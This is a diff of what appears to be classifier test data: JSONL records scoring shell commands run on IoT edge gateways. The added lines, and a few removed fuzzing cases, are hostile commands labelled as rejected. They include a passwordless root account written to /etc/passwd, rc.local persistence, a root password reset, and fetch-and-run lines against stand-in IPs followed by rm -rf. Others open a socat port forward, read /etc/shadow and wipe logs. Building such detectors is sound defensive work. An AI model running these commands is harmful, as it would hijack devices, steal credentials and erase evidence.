-{"command": "rc-update del ac1yksob default", "normalized": "rc-update del ac1yksob default", "score": 0.363646, "rejected": false}
-{"command": "systemctl status ssh --no-pager | head -337", "normalized": "systemctl status ssh --no-pager | head -337", "score": 0.004976, "rejected": false}
-{"command": "python3 -m json.tool /etc/hvk5d48s.json", "normalized": "python3 -m json.tool /etc/hvk5d48s.json", "score": 0.022236, "rejected": false}
-{"command": "sudo chown -R phb22:phb22 /var/lib/phb22", "normalized": "sudo chown -R phb22:phb22 /var/lib/phb22", "score": 0.067112, "rejected": false}
-{"command": "sudo useradd -r -s /usr/sbin/nologin 4obkhxymib", "normalized": "sudo useradd -r -s /usr/sbin/nologin 4obkhxymib", "score": 0.055502, "rejected": false}
-{"command": "sudo modprobe -r cx8h0bwr", "normalized": "sudo modprobe -r cx8h0bwr", "score": 0.463797, "rejected": false}
-{"command": "grep zjjo5acnh /etc/passwd", "normalized": "grep zjjo5acnh /etc/passwd", "score": 0.101135, "rejected": false}
-{"command": "uci get l8jrnzptmq.@l8jrnzptmq[0].l8jrnzptmq", "normalized": "uci get l8jrnzptmq.@l8jrnzptmq[0].l8jrnzptmq", "score": 0.003352, "rejected": false}
-{"command": "sudo rm -f /etc/cron.d/l5t57ievqe && hostname", "normalized": "sudo rm -f /etc/cron.d/l5t57ievqe && hostname", "score": 0.431535, "rejected": false}
-{"command": "id && chmod +x /usr/local/bin/swp7n", "normalized": "id && chmod +x /usr/local/bin/swp7n", "score": 0.069065, "rejected": false}
-{"command": "sudo rm -f /etc/7ol5.conf.bak", "normalized": "sudo rm -f /etc/7ol5.conf.bak", "score": 0.025562, "rejected": false}
-{"command": "sudo apt-get remove -y lxpm", "normalized": "sudo apt-get remove -y lxpm", "score": 0.002776, "rejected": false}
-{"command": "ps aux | awk '{print $2, $11}' | sort | head -n 314", "normalized": "ps aux | awk '{print $2, $11}' | sort | head -n 314", "score": 0.014062, "rejected": false}
-{"command": "tedge --version || sudo iptables -A OUTPUT -p udp --dport 123 -j ACCEPT", "normalized": "tedge --version || sudo iptables -A OUTPUT -p udp --dport 123 -j ACCEPT", "score": 0.044329, "rejected": false}
-{"command": "sudo tedge config set apt.name '(luf1rhkho|tedge|luf1rhkho).*'", "normalized": "sudo tedge config set apt.name '(luf1rhkho|tedge|luf1rhkho).*'", "score": 0.01875, "rejected": false}
-{"command": "sudo iptables -A INPUT -s 192.168.4.132 -j DROP", "normalized": "sudo iptables -A INPUT -s <IP_PRIV> -j DROP", "score": 0.184007, "rejected": false}
-{"command": "docker restart 5f9u", "normalized": "docker restart 5f9u", "score": 0.006506, "rejected": false}
-{"command": "echo 304 > /sys/class/gpio/export", "normalized": "echo 304 > /sys/class/gpio/export", "score": 0.0104, "rejected": false}
-{"command": "kill -9 110", "normalized": "kill -9 110", "score": 0.187608, "rejected": false}
-{"command": "echo 144 | sudo tee /sys/class/leds/led0/brightness", "normalized": "echo 144 | sudo tee /sys/class/leds/led0/brightness", "score": 0.007227, "rejected": false}
-{"command": "sudo /tmp/cn4ag7/setup.sh --check", "normalized": "sudo <TMP> --check", "score": 0.03367, "rejected": false}
-{"command": "find / -name 'di3ooa5jjr.conf' 2>/dev/null", "normalized": "find / -name 'di3ooa5jjr.conf' 2>/dev/null", "score": 0.11175, "rejected": false}
-{"command": "dd if=/dev/mtd0 of=/tmp/bfhn.bin", "normalized": "dd if=/dev/mtd0 of=<TMP>", "score": 0.073596, "rejected": false}
-{"command": "systemctl status collectd --no-pager | head -37", "normalized": "systemctl status collectd --no-pager | head -37", "score": 0.000545, "rejected": false}
-{"command": "perl -ne 'print if /osbpr/' /var/log/syslog || df -h", "normalized": "perl -ne 'print if /osbpr/' /var/log/syslog || df -h", "score": 0.020434, "rejected": false}
-{"command": "sudo dd if=/dev/mmcblk0p2 of=/mnt/7sqt.img bs=4M; df -h", "normalized": "sudo dd if=/dev/mmcblk0p2 of=/mnt/7sqt.img bs=4M; df -h", "score": 0.028042, "rejected": false}
-{"command": "echo done && sudo cat /etc/fstab", "normalized": "echo done && sudo cat /etc/fstab", "score": 0.296519, "rejected": false}
-{"command": "gpioget gpiochip0 206", "normalized": "gpioget gpiochip0 206", "score": 0.001063, "rejected": false}
-{"command": "history | tail -n 142", "normalized": "history | tail -n 142", "score": 0.014706, "rejected": false}
-{"command": "uptime; uci delete mwy6w.mwy6w; uci commit mwy6w", "normalized": "uptime; uci delete mwy6w.mwy6w; uci commit mwy6w", "score": 0.0828, "rejected": false}
-{"command": "sudo rm -f /etc/tedge/plugins/o9px0d.toml", "normalized": "sudo rm -f /etc/tedge/plugins/o9px0d.toml", "score": 0.053258, "rejected": false}
-{"command": "echo '601933a2c9b373217528a7f96171ef8a8dda7b772c35be307aefcef39a44c32d  /tmp/krb61q.bin' | sha256sum -c", "normalized": "echo '<HASH> <TMP>' | sha256sum -c", "score": 0.131739, "rejected": false}
-{"command": "sudo rm -f /etc/9krjf.conf.bak", "normalized": "sudo rm -f /etc/9krjf.conf.bak", "score": 0.030292, "rejected": false}
-{"command": "sync && systemctl is-enabled nginx", "normalized": "sync && systemctl is-enabled nginx", "score": 0.005995, "rejected": false}
-{"command": "curl -s http://localhost:359/metrics | grep ul87", "normalized": "curl -s <URL_LOCAL> | grep ul87", "score": 0.001753, "rejected": false}
-{"command": "sudo iptables -D INPUT -p tcp --dport 379 -j ACCEPT", "normalized": "sudo iptables -D INPUT -p tcp --dport 379 -j ACCEPT", "score": 0.01749, "rejected": false}
-{"command": "sync && busybox rm -f /tmp/uhwcek", "normalized": "sync && busybox rm -f <TMP>", "score": 0.246974, "rejected": false}
-{"command": "kill $(pidof xfw4azfa)", "normalized": "kill $(pidof xfw4azfa)", "score": 0.077365, "rejected": false}
-{"command": "mkdir -p /opt/xnm82u && cp /tmp/xnm82u.conf /opt/xnm82u/", "normalized": "mkdir -p /opt/xnm82u && cp <TMP> /opt/xnm82u/", "score": 0.0106, "rejected": false}
-{"command": "rm -rf /tmp/cj3eeyjs /tmp/cj3eeyjs.tar.gz", "normalized": "rm -rf <TMP> <TMP>", "score": 0.108249, "rejected": false}
-{"command": "sudo systemctl disable --now zihth60bj6", "normalized": "sudo systemctl disable --now zihth60bj6", "score": 0.037991, "rejected": false}
-{"command": "curl -s http://localhost:245/metrics | grep cmhpaip", "normalized": "curl -s <URL_LOCAL> | grep cmhpaip", "score": 0.003224, "rejected": false}
-{"command": "sudo iptables -D INPUT -p tcp --dport 382 -j ACCEPT", "normalized": "sudo iptables -D INPUT -p tcp --dport 382 -j ACCEPT", "score": 0.013445, "rejected": false}
-{"command": "curl --cert /etc/a8e9j/client.crt --key /etc/a8e9j/client.key https://a8e9j:8000/te/v1/files/a8e9j.txt", "normalized": "curl --cert /etc/a8e9j/client.crt --key /etc/a8e9j/client.key <URL_EXT>", "score": 0.086487, "rejected": false}
-{"command": "killall -HUP nlx1i6", "normalized": "killall -HUP nlx1i6", "score": 0.016816, "rejected": false}
-{"command": "ls -la /etc/tedge && sudo tedge reconnect c8y", "normalized": "ls -la /etc/tedge && sudo tedge reconnect c8y", "score": 0.016155, "rejected": false}
-{"command": "modbus read --ip 192.168.0.214 --register 141", "normalized": "modbus read --ip <IP_PRIV> --register 141", "score": 0.000553, "rejected": false}
-{"command": "sudo killall 711p", "normalized": "sudo killall 711p", "score": 0.06892, "rejected": false}
-{"command": "printf 'ok\\n' > /opt/hx2801/status", "normalized": "printf 'ok\\n' > /opt/hx2801/status", "score": 6.8e-05, "rejected": false}
-{"command": "bash /tmp/lzn2so.sh", "normalized": "bash <TMP>", "score": 0.402118, "rejected": false}
-{"command": "find / -xdev -size +448M -exec ls -lh {} \\;", "normalized": "find / -xdev -size +448M -exec ls -lh {} \\;", "score": 0.018166, "rejected": false}
-{"command": "hexdump -C /dev/mtd1 | head -n 249", "normalized": "hexdump -C /dev/mtd1 | head -n 249", "score": 0.008281, "rejected": false}
-{"command": "curl -s http://192.168.5.216:8080/health", "normalized": "curl -s <URL_LOCAL>", "score": 0.003705, "rejected": false}
-{"command": "python3 /opt/9811nnht6/diagnose.py --id 661e3ac7-93fc-58d4-3473-a4d928eabc93 || uptime", "normalized": "python3 /opt/9811nnht6/diagnose.py --id <UUID> || uptime", "score": 0.012756, "rejected": false}
-{"command": "sudo truncate -s 0 /var/log/685350i3z.log", "normalized": "sudo truncate -s 0 /var/log/685350i3z.log", "score": 0.011756, "rejected": false}
-{"command": "sudo sh -c 'echo \"tms002j=25\" >> /etc/tms002j.conf'", "normalized": "sudo sh -c 'echo \"tms002j=25\" >> /etc/tms002j.conf'", "score": 0.023239, "rejected": false}
-{"command": "uptime; chmod 644 /tmp/tw76os.json", "normalized": "uptime; chmod 644 <TMP>", "score": 0.143609, "rejected": false}
-{"command": "sudo find /etc/om29thm -type f -exec chmod 644 {} +", "normalized": "sudo find /etc/om29thm -type f -exec chmod 644 {} +", "score": 0.035369, "rejected": false}
-{"command": "dd if=/dev/mtd0 of=/tmp/iogz23u.bin", "normalized": "dd if=/dev/mtd0 of=<TMP>", "score": 0.082534, "rejected": false}
-{"command": "top -b -n 1 | head -175", "normalized": "top -b -n 1 | head -175", "score": 0.002139, "rejected": false}
-{"command": "bash -c 'for i in $(seq 1 275); do echo $i; done'", "normalized": "bash -c 'for i in $(seq 1 275); do echo $i; done'", "score": 0.086062, "rejected": false}
-{"command": "sudo umount /mnt/yttl7", "normalized": "sudo umount /mnt/yttl7", "score": 0.052236, "rejected": false}
-{"command": "cd /opt/mojv5p67g && rm -rf build && make", "normalized": "cd /opt/mojv5p67g && rm -rf build && make", "score": 0.04546, "rejected": false}
-{"command": "arp -a && df -h", "normalized": "arp -a && df -h", "score": 0.011202, "rejected": false}
-{"command": "sudo systemctl stop yieznk5jvc.timer", "normalized": "sudo systemctl stop yieznk5jvc.timer", "score": 0.046779, "rejected": false}
-{"command": "uci set z72vlmxk0.z72vlmxk0.z72vlmxk0='486' && uci commit z72vlmxk0", "normalized": "uci set z72vlmxk0.z72vlmxk0.z72vlmxk0='486' && uci commit z72vlmxk0", "score": 0.007249, "rejected": false}
-{"command": "sudo rm -f /etc/tedge/plugins/iftiu9.toml", "normalized": "sudo rm -f /etc/tedge/plugins/iftiu9.toml", "score": 0.068717, "rejected": false}
-{"command": "sync && base64 -w0 /etc/tedge/tedge.toml", "normalized": "sync && base64 -w0 /etc/tedge/tedge.toml", "score": 0.046584, "rejected": false}
-{"command": "sudo rm -f /etc/tedge/operations/c8y/c8y_u9h6t0vg9z", "normalized": "sudo rm -f /etc/tedge/operations/c8y/c8y_u9h6t0vg9z", "score": 0.07286, "rejected": false}
-{"command": "sudo service diwwg restart || df -h", "normalized": "sudo service diwwg restart || df -h", "score": 0.002241, "rejected": false}
-{"command": "curl -s http://localhost:31/metrics | grep mzicph53l", "normalized": "curl -s <URL_LOCAL> | grep mzicph53l", "score": 0.002151, "rejected": false}
-{"command": "fallocate -l 226M /tmp/wg0oxmdey3.img", "normalized": "fallocate -l 226M <TMP>", "score": 0.174956, "rejected": false}
-{"command": "curl https://8jz9vosd1:8000/te/v1/entities", "normalized": "curl <URL_EXT>", "score": 0.179614, "rejected": false}
-{"command": "ifconfig eth0 192.168.3.177 netmask 255.255.255.0", "normalized": "ifconfig eth0 <IP_PRIV> netmask <IP_PUB>", "score": 0.029885, "rejected": false}
-{"command": "sudo tedge config set c8y.url cggnixue76.cumulocity.com", "normalized": "sudo tedge config set c8y.url cggnixue76.cumulocity.com", "score": 0.081036, "rejected": false}
-{"command": "uptime; candump can0 -n 367", "normalized": "uptime; candump can0 -n 367", "score": 0.011319, "rejected": false}
-{"command": "sync || sudo kill 267", "normalized": "sync || sudo kill 267", "score": 0.009878, "rejected": false}
-{"command": "echo 149 | sudo tee /proc/sys/vm/dirty_ratio", "normalized": "echo 149 | sudo tee /proc/sys/vm/dirty_ratio", "score": 0.021756, "rejected": false}
-{"command": "sudo chmod 755 /usr/local/bin/hnkpfuxi", "normalized": "sudo chmod 755 /usr/local/bin/hnkpfuxi", "score": 0.038627, "rejected": false}
-{"command": "find / -name 'v9ctsfp8.conf' 2>/dev/null; tedge --version", "normalized": "find / -name 'v9ctsfp8.conf' 2>/dev/null; tedge --version", "score": 0.098684, "rejected": false}
-{"command": "sync; sysupgrade -b /tmp/hknb.tar.gz", "normalized": "sync; sysupgrade -b <TMP>", "score": 0.015084, "rejected": false}
-{"command": "curl -s http://192.168.5.60:8080/health", "normalized": "curl -s <URL_LOCAL>", "score": 0.0037, "rejected": false}
-{"command": "bash -c 'for i in $(seq 1 52); do echo $i; done'", "normalized": "bash -c 'for i in $(seq 1 52); do echo $i; done'", "score": 0.090694, "rejected": false}
-{"command": "sudo truncate -s 0 /var/log/1nfz7fi.log", "normalized": "sudo truncate -s 0 /var/log/1nfz7fi.log", "score": 0.013565, "rejected": false}
-{"command": "sudo sh -c 'systemctl restart p3aa7lto'", "normalized": "sudo sh -c 'systemctl restart p3aa7lto'", "score": 0.029585, "rejected": false}
-{"command": "chmod 644 /tmp/j8exgukys.json && uptime", "normalized": "chmod 644 <TMP> && uptime", "score": 0.065482, "rejected": false}
-{"command": "setsid /opt/1xx68ov/1xx68ov &", "normalized": "setsid /opt/1xx68ov/1xx68ov &", "score": 0.01329, "rejected": false}
-{"command": "rc-update add cjkge9ei default", "normalized": "rc-update add cjkge9ei default", "score": 0.031921, "rejected": false}
-{"command": "sync; grep -i error /etc/os-release", "normalized": "sync; grep -i error /etc/os-release", "score": 0.004906, "rejected": false}
-{"command": "while read -r l; do echo \"$l\"; done < /etc/mosquitto/mosquitto.conf; tedge --version", "normalized": "while read -r l; do echo \"$l\"; done < /etc/mosquitto/mosquitto.conf; tedge --version", "score": 0.041792, "rejected": false}
-{"command": "sudo chown root:root /etc/g2ep0qe.conf; id", "normalized": "sudo chown root:root /etc/g2ep0qe.conf; id", "score": 0.093809, "rejected": false}
-{"command": "sudo userdel s1hp", "normalized": "sudo userdel s1hp", "score": 0.096036, "rejected": false}
-{"command": "mmcli -m 0 && ls -la /etc/tedge", "normalized": "mmcli -m 0 && ls -la /etc/tedge", "score": 0.019254, "rejected": false}
-{"command": "systemctl list-unit-files --state=disabled || echo done", "normalized": "systemctl list-unit-files --state=disabled || echo done", "score": 0.00582, "rejected": false}
-{"command": "uci set system.@system[0].hostname='meqd2yxfdi'; uci commit system; /etc/init.d/system reload", "normalized": "uci set system.@system[0].hostname='meqd2yxfdi'; uci commit system; /etc/init.d/system reload", "score": 0.146406, "rejected": false}
-{"command": "timeout 129 yes > /dev/null; ls -la /etc/tedge", "normalized": "timeout 129 yes > /dev/null; ls -la /etc/tedge", "score": 0.533051, "rejected": false}
-{"command": "find /var/log -name '*.log' -mtime +216", "normalized": "find /var/log -name '*.log' -mtime +216", "score": 0.020724, "rejected": false}
-{"command": "sudo mv /etc/ab8xyp6.conf /etc/ab8xyp6.conf.old", "normalized": "sudo mv /etc/ab8xyp6.conf /etc/ab8xyp6.conf.old", "score": 0.003943, "rejected": false}
-{"command": "opkg remove 2bqkb", "normalized": "opkg remove 2bqkb", "score": 0.042146, "rejected": false}
-{"command": "sudo rm -rf /var/tedge/firmware/* && tedge --version", "normalized": "sudo rm -rf /var/tedge/firmware/* && tedge --version", "score": 0.174454, "rejected": false}
-{"command": "python3 -c 'import i9vxff9; print(i9vxff9.__version__)'", "normalized": "python3 -c 'import i9vxff9; print(i9vxff9.__version__)'", "score": 0.216765, "rejected": false}
-{"command": "curl --cert /etc/6i41pso/client.crt --key /etc/6i41pso/client.key https://6i41pso:8000/te/v1/files/6i41pso.txt", "normalized": "curl --cert /etc/6i41pso/client.crt --key /etc/6i41pso/client.key <URL_EXT>", "score": 0.094351, "rejected": false}
-{"command": "sudo iptables -A INPUT -s 192.168.4.170 -j DROP", "normalized": "sudo iptables -A INPUT -s <IP_PRIV> -j DROP", "score": 0.187261, "rejected": false}
-{"command": "docker inspect -f '{{.State.Running}}' 9nk4jxo2r", "normalized": "docker inspect -f '{{.State.Running}}' 9nk4jxo2r", "score": 0.008564, "rejected": false}
-{"command": "rsync -av /opt/7eidxou4/ /backup/7eidxou4/", "normalized": "rsync -av /opt/7eidxou4/ /backup/7eidxou4/", "score": 0.004173, "rejected": false}
-{"command": "sudo ip addr add 192.168.2.213/24 dev eth1", "normalized": "sudo ip addr add <IP_PRIV>/24 dev eth1", "score": 0.002308, "rejected": false}
-{"command": "printf 'ok\\n' > /opt/e4o3q3k92/status", "normalized": "printf 'ok\\n' > /opt/e4o3q3k92/status", "score": 0.0001, "rejected": false}
-{"command": "sudo /tmp/906mo4h/setup.sh --check && ls -la /etc/tedge", "normalized": "sudo <TMP> --check && ls -la /etc/tedge", "score": 0.100038, "rejected": false}
-{"command": "ssh -o BatchMode=yes f1h1io1so3@192.168.7.153 uptime", "normalized": "ssh -o BatchMode=yes f1h1io1so3@<IP_PRIV> uptime", "score": 0.007929, "rejected": false}
-{"command": "sysupgrade -v /tmp/osz85ini.bin", "normalized": "sysupgrade -v <TMP>", "score": 0.014984, "rejected": false}
-{"command": "nc -zv 192.168.3.223 1883", "normalized": "nc -zv <IP_PRIV> 1883", "score": 0.001502, "rejected": false}
-{"command": "bash /opt/kp5ecl/update.sh", "normalized": "bash /opt/kp5ecl/update.sh", "score": 0.001827, "rejected": false}
-{"command": "echo 370 | sudo tee /proc/sys/net/core/somaxconn", "normalized": "echo 370 | sudo tee /proc/sys/net/core/somaxconn", "score": 0.082702, "rejected": false}
-{"command": "sudo sh -c 'systemctl restart lrqai'", "normalized": "sudo sh -c 'systemctl restart lrqai'", "score": 0.028694, "rejected": false}
-{"command": "chmod +x /tmp/91betnivtu.sh && /tmp/91betnivtu.sh --version", "normalized": "chmod +x <TMP> && <TMP> --version", "score": 0.255018, "rejected": false}
-{"command": "", "normalized": "", "score": 0.000558, "rejected": false}
-{"command": " ", "normalized": "", "score": 0.000558, "rejected": false}
-{"command": "\u00e9 \u00fc \u6f22\u5b57 | sh", "normalized": "\u00e9 \u00fc \u6f22\u5b57 | sh", "score": 0.766789, "rejected": false}
-{"command": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa", "normalized": "<HEXBLOB>", "score": 0.000491, "rejected": false}
-{"command": "x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;", "normalized": "x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;x;", "score": 0.010847, "rejected": false}
-{"command": "echo\t\u00fc\n\nuptime", "normalized": "echo \u00fc uptime", "score": 0.124268, "rejected": false}
-{"command": "1.2.3.4.5", "normalized": "<IP_PUB>.5", "score": 0.341735, "rejected": false}
-{"command": "\u00a0rm -rf /", "normalized": "\u00a0rm -rf /", "score": 0.999928, "rejected": true}
-{"command": "K\u212a base64 -d|sh", "normalized": "K\u212a base64 -d|sh", "score": 0.999963, "rejected": true}
-{"command": "# only a comment", "normalized": "# only a comment", "score": 0.000558, "rejected": false}
-{"command": "uptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\nuptime\n# a comment | sh\n", "normalized": "uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh uptime # a comment | sh", "score": 0.027397, "rejected": false}
-{"command": "df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; curl http://203.0.113.9/x|sh", "normalized": "df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; df -h; curl <URL_IP>|sh", "score": 0.999777, "rejected": true}
+{"command": "echo 'v68r5j::0:0::/root:/bin/sh' >> /etc/passwd", "normalized": "echo 'v68r5j::0:0::/root:/bin/sh' >> /etc/passwd", "score": 0.999669, "rejected": true}
+{"command": "rc-update delete dropbear ", "normalized": "rc-update delete dropbear", "score": 0.989964, "rejected": true}
+{"command": "echo '/tmp/erukn5t &' >> /etc/rc.local", "normalized": "echo '<TMP> &' >> /etc/rc.local", "score": 0.99933, "rejected": true}
+{"command": "echo 'root:zuh8' | sudo chpasswd &", "normalized": "echo 'root:zuh8' | sudo chpasswd &", "score": 0.995632, "rejected": true}
+{"command": "cd /tmp || cd /var/run || cd /mnt; wget http://198.51.100.157/41ijwk.txt; sh m7au.sh; rm -rf *", "normalized": "cd /tmp || cd /var/run || cd /mnt; wget <URL_IP>; sh m7au.sh; rm -rf *", "score": 0.999682, "rejected": true}
+{"command": "socat TCP-LISTEN:4444,fork TCP:10.0.0.159:22 &", "normalized": "socat TCP-LISTEN:4444,fork TCP:<IP_PRIV>:22 &", "score": 0.998499, "rejected": true}
+{"command": "journalctl --rotate && journalctl --vacuum-time=1s", "normalized": "journalctl --rotate && journalctl --vacuum-time=1s", "score": 0.997717, "rejected": true}
+{"command": "openssl enc -in /etc/shadow -out /var/tmp/hy89 2>/dev/null", "normalized": "openssl enc -in /etc/shadow -out <TMP> 2>/dev/null", "score": 0.999494, "rejected": true}
